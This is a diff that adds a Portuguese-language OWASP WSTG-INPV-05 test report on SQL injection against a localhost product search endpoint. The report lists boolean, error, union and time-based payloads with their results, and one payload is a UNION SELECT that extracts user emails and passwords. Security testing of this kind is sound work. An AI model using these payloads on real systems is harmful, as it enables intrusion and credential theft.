@@ -1,0 +1,28 @@
+Verificacao de validacao de entrada (SQL Injection) - WSTG-INPV-05
+Endpoint alvo: http://localhost:3000/rest/products/search
+
+=== Categoria: boolean-based ===
+  termo="apple' OR '1'='1" -> status=200 tempo=0.02s leaks=[] -> OK (resultado normal ou erro controlado, sem exposicao)
+  termo="nonexistent' OR 1=1--" -> status=500 tempo=0.02s leaks=['sqlite', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+
+=== Categoria: error-based ===
+  termo="'" -> status=200 tempo=0.03s leaks=[] -> OK (resultado normal ou erro controlado, sem exposicao)
+  termo="apple' AND 1=CONVERT(int,(SELECT @@version))--" -> status=500 tempo=0.02s leaks=['sqlite', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+
+=== Categoria: union-based ===
+  termo="apple' UNION SELECT 1,2,3,4,5,6,7,8,9--" -> status=500 tempo=0.02s leaks=['sqlite', 'syntax error', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+  termo="apple' UNION SELECT email,password,3,4,5,6,7,8,9 FROM Users--" -> status=500 tempo=0.03s leaks=['sqlite', 'syntax error', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+
+=== Categoria: time-based-blind ===
+  termo="apple'; WAITFOR DELAY '0:0:5'--" -> status=500 tempo=0.02s leaks=['sqlite', 'syntax error', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+  termo="apple' AND SLEEP(5)--" -> status=500 tempo=0.03s leaks=['sqlite', 'stacktrace', 'SQLITE_ERROR'] -> FALHA (erro 500 ou estrutura interna exposta na resposta)
+
+======================================================================
+RELATORIO FINAL (por categoria, conforme exigido pelo WSTG-INPV-05)
+======================================================================
+- boolean-based: 1 OK / 0 suspeita(s) / 1 falha(s) (de 2 termos testados)
+- error-based: 1 OK / 0 suspeita(s) / 1 falha(s) (de 2 termos testados)
+- union-based: 0 OK / 0 suspeita(s) / 2 falha(s) (de 2 termos testados)
+- time-based-blind: 0 OK / 0 suspeita(s) / 2 falha(s) (de 2 termos testados)
+
+Conclusao geral: Pelo menos uma categoria apresentou comportamento anomalo ou suspeito - ver detalhes acima.
